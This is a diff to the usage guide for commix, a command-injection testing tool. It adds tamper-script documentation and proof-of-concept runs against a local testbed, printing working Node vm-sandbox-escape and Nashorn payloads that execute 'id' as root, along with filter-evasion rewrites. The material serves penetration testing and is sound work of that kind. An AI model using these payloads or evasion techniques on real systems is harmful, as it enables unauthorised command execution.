@@ -1,9 +1,11 @@
 This guide breaks down every critical option, command, and technique you need to master commix’s full range of features and capabilities.
 
 Where a section shows a **PoC**, the lines under it are what that run actually printed, captured
-against the [commix-testbed](https://github.com/commixproject/commix-testbed) running locally at
-`http://localhost:8081` - so the output is the tool's own rather than a reconstruction of it. A PoC
-that was taken against anything else says so where it stands.
+against the [commix-testbed](https://github.com/commixproject/commix-testbed) running locally - so
+the output is the tool's own rather than a reconstruction of it. The port it answers on is only
+whatever that run mapped it to, and two of the scenarios are not served by its Apache at all - the
+JavaScript and the Java one each run as a standalone server on a port of their own. A PoC taken
+anywhere other than the testbed's own site names the address it was taken against.
 
 ```
 Usage: python commix.py [option(s)]
@@ -575,7 +577,7 @@ python commix.py --version
 ```
 
 ```text
-v4.2.dev224
+vN.N.devXYZ
 ```
 
 ### Update to latest development version
@@ -1157,6 +1159,7 @@ This option is the main entry point for commix to begin injection testing. You m
 
 > [!NOTE]
 > - A fragment (e.g. `#section`) is ignored, with a warning, since it never leaves the browser and a payload placed after it would not reach the target.
+> - A URL given without a scheme is read as an HTTP one (i.e. `commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1` is read as `http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1`), unless it names port 443, which is read as HTTPS.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"
@@ -3222,12 +3225,14 @@ This option applies one or more tamper scripts to the injection payloads, to get
 A filtered whitespace does not have to be named here. Where nothing is confirmed with a plain one, commix offers to go around it rather than giving up:
 
 ```text
-Do you want commix to try again in case plain whitespace is being filtered (e.g. by using whitespace tamper script(s))? [Y/n] Y
+Do you want commix to try again in case plain whitespace is being filtered (e.g. by using whitespace tamper scripts)? [Y/n] Y
 [info] Loading tamper module 'space2ifs'.
 [info] POST parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 Answering yes sends the techniques around again with `${IFS}` in place of each space, and again with a tab where `$` turns out to be filtered along with the whitespace. Answering no leaves the run as it was. Naming the script here instead skips the question and pins the payload to that one substitute from the start, which is what makes it worth naming when a particular target needs exactly one of them.
+
+A filtered `-` is offered the same way, as a question of its own: every numeric test commix writes leans on `-eq`/`-ne`, so where nothing is confirmed and `dashlesstest` has not already been applied, commix asks before going around again with its tests written without one.
 
 > [!NOTE]
 > - Combinations that would corrupt each other's output are rejected up front, with a message naming both scripts.
@@ -3421,6 +3426,54 @@ Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
 ```
+
+The same grammar also reaches a Node sink that is not a plain `eval()`: one evaluating inside a `vm`
+sandbox, where `require` is simply not among the globals the sandbox was given. What the sandbox
+cannot take away is the prototype chain of the values passed into it, so a function constructor
+reached through it returns one compiled outside the sandbox, where `process` is in scope again -
+which is what [`--tamper=jsvmescape`](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts)
+writes in `require()`'s place:
+
+```bash
+python commix.py --url="http://localhost:8087/vm-sandbox" --data="rule=0" --eval=javascript --tamper=jsvmescape --technique=r --os-cmd="id"
+```
+
+**PoC (verified against `http://localhost:8087`):**
+```text
+Identified the following injection point(s) with a total of 24 HTTP(S) requests:
+Parameter: rule (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: 0+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo $((24+60))").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()+this.constructor.constructor("return process")().mainModule.require("child_process").execSync("echo DKZEWX").toString()
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
+```
+
+The same `javascript` grammar also reaches a sink that is not Node at all: Java's own Nashorn engine
+parses the same syntax. That scenario is served by its own JDK process on another port again, for a
+reason of its own - Nashorn shipped with the JDK from 8 to 14 and was removed in 15, while the newest
+JDK the testbed's base image can install is 7, which never had it. Two of the things the grammar
+writes are newer than the ECMAScript version Nashorn implements, and `require()` resolves to nothing
+outside Node, so this sink is reached with [`--tamper=nashornexec`](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts):
+
+```bash
+python commix.py --url="http://localhost:8088/" --data="rule=1" --eval=javascript --tamper=nashornexec --technique=r --os-cmd="id"
+```
+
+**PoC (verified against `http://localhost:8088`):**
+```text
+Identified the following injection point(s) with a total of 24 HTTP(S) requests:
+Parameter: rule (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: 1+(function(m){if(m=="child_process")return{execSync:function(c){ ... }};if(m=="fs")return{readFileSync:function(p){ ... }};})("child_process").execSync("echo QTAUEK").toString()+ ...
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=0(root) gid=0(root) groups=0(root)'
+```
+
+> [!NOTE]
+> The shim above is written out once per command the payload runs, so the real payload carries four
+> copies of it - abbreviated here, since nothing after the first adds anything to read.
 
 `powershell` reaches a PowerShell `Invoke-Expression` sink the same way. It is the one language here
 where `Invoke-Expression` is not how the grammar itself runs a command: that cmdlet reads a string as
@@ -4716,12 +4769,12 @@ column below records those restrictions.
 
 | Group | Count | Rewrites |
 |---|---|---|
-| Code injection | 11 | what an `--eval` language's own grammar produces, one script per language |
+| Code injection | 11 | what an `--eval` language's own grammar produces - unevenly, five of them for PHP alone and none at all for Perl or PowerShell |
 | Quoting | 12 | characters, so a command name, path or whole payload no longer looks the way a filter expects |
 | Whitespace | 9 | the space between a command and its arguments |
 | Obfuscation | 10 | the command itself - its name, its path, the order its characters come in |
 | Timing | 3 | what the delay-based techniques wait with |
-| Other | 2 | something other than the command - a request header, or the locale the payload measures in |
+| Other | 1 | something other than the command - a request header |
 
 #### Code injection
 
@@ -4740,7 +4793,7 @@ language.
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
 | `basicobjectescape` | Ruby code injection only | Runs the whole payload with `Kernel` as `self` (`::Kernel.instance_eval{ ... }`), for a sink evaluating Ruby inside a `BasicObject` instance rather than a plain `eval()`. |
 | `jsvmescape` | JavaScript code injection only | Reaches the payload's own `require()` through the constructor chain (`this.constructor.constructor("return process")()`), for a sink evaluating inside a Node `vm` sandbox rather than a plain `eval()`. |
-| `nashornexec` | JavaScript code injection only | Rewrites the payload's own `require()` calls into a Java-interop shim, and its `trimEnd()` into an ECMAScript-5 equivalent, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node. |
+| `nashornexec` | JavaScript code injection only | Rewrites the payload's own `require()` calls into a Java-interop shim, and its arrow function and `trimEnd()` into ECMAScript-5 equivalents, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node. |
 | `luadebugescape` | Lua code injection only | Reaches the payload's own `os`/`io` calls through `debug.getregistry()._LOADED`, for a sink evaluating Lua with a restricted environment that leaves them out of it. |
 
 #### Quoting
@@ -4791,7 +4844,7 @@ reads no longer matches what it is looking for.
 | `cmd2wildcard` | POSIX shell | Replaces the paths in the user-supplied operating system command with wildcards (/[b]in/[c]at). |
 | `dashlesstest` | POSIX shell, not eval | Runs `test`'s numeric comparisons without a "-" of their own - equality as string comparison, ordering through `expr`, whichever side of the comparison holds the plain number - for a target that strips a bare "-" outright. |
 | `noletters` | POSIX shell, not eval | Rewrites a bare command name in a given payload as a filename glob of the same length (echo -> /???/????), resolved by the shell against '/bin' rather than typed as a word. Only reaches a target whose '/bin' holds exactly one file of that length; an ambiguous match is left as the glob and fails outright. |
-| `printf2echo` | POSIX shell, not eval, pipe separator only | Replaces the printf-based ASCII to Decimal `printf '%d' "'$char"` with `echo -n $char \| od -An -tuC \| xargs`. The two pipes cannot be written out of it, so it is written only where a pipe is the separator being proved - under any other one they would be operators of its own. `od` counts unsigned, so the arithmetic that brings a signed reading back into range goes out with the reading itself. |
+| `printf2echo` | POSIX shell, not eval, pipe separator only | Replaces the printf-based ASCII to Decimal `printf '%d' "'$char"` with `echo -n $char \| od -An -tuC \| xargs`. The two pipes cannot be written out of it, so it is written only where a pipe is the separator being proved - under any other one they would be operators of its own. `od` counts unsigned, so the arithmetic that brings a signed reading back into range goes out with the reading itself. The time-based and tempfile-based techniques' pipe branches read each byte with `od` directly, so this script changes nothing for them; it reaches only byte readings in boolean-based payloads that use the `printf '%d'` form under a pipe. |
 | `randomcase` | any | Replaces each character in a user-supplied OS command's name with a random case, read back by `awk` where the shell cares which case it was given. Only the name, on either target - a fold over the arguments would lower their own letters with it. |
 | `rev` | POSIX shell | Reverses (characterwise) the user-supplied operating system commands in a given payload - read back by `awk` where the separator under test is a `;` or a newline, and by `rev` through a pipe where it is anything else. |
 | `slash2env` | POSIX shell, not eval | Replaces slashes (/) with environment variable value '${PATH%%u*}'. |
@@ -4811,7 +4864,6 @@ Swap what the delay-based techniques ask the shell to wait with.
 
 | Script | Applies to | Description |
 |---|---|---|
-| `bytelength` | POSIX shell, not eval | Pins the locale a payload measures its own output in, so a length counted by the shell agrees with the byte the retrieval asks for - for a target whose `/bin/sh` counts characters rather than bytes (`bash` or `ksh` in a UTF-8 locale). There the length comes back short on any output that is not ASCII, truncating whatever follows the first such character; output that is all ASCII cannot disagree, which is why this is not applied to every run. Worth reaching for where less came back than was expected. |
 | `xforwardedfor` | any | Appends a fake HTTP header 'X-Forwarded-For' (and similar). |
 
 "POSIX shell" names what the script's syntax needs - `$IFS`, backticks, `printf` and the like - and
@@ -4858,7 +4910,7 @@ python commix.py --list-tampers
 ```text
 [info] Listing available tamper scripts.
 * jsvmescape.py - Reaches the payload's own require() through the constructor chain, for a sink evaluating inside a Node 'vm' sandbox rather than a plain eval().
-* nashornexec.py - Rewrites the grammar's require() calls into a Java-interop shim, and its one ES2019 string
+* nashornexec.py - Rewrites the grammar's require() calls into a Java-interop shim, and its arrow function and trimEnd() into ECMAScript-5 equivalents, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node.
 * phpconcat.py - Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec').
 * phphexname.py - Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63").
 ```
